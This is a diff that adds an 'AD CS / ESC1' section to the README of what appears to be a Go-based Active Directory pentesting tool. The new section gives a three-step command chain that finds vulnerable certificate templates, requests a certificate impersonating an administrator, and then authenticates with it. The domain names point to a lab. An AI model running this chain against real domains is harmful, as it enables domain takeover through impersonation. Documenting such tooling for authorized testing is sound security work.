@@ -232,6 +232,23 @@ gfdb shares           # shares discovered, with access
 gfdb -w <workspace> … # read a non-default workspace
 ```
 
+## AD CS / ESC1
+
+Full chain against a vulnerable certificate template:
+
+```bash
+# 1. detect vulnerable templates (ESC1...) and the CA name
+gf ldap 10.1.10.11 -u user -p pass --adcs
+
+# 2. request a cert for the ESC1 template, impersonating a target (SAN UPN)
+gf smb 10.1.10.11 -u user -p pass --req-cert --ca north-WINTERFELL-CA \
+   --template ESC1 --alt-upn administrator@north.sevenkingdoms.local
+#    -> writes administrator.crt / administrator.key
+
+# 3. authenticate as the impersonated user with the cert (PKINIT)
+gf ldap 10.1.10.11 -u administrator --cert administrator.crt --key administrator.key --users
+```
+
 ## Built With
 
 - [Go](https://golang.org/)
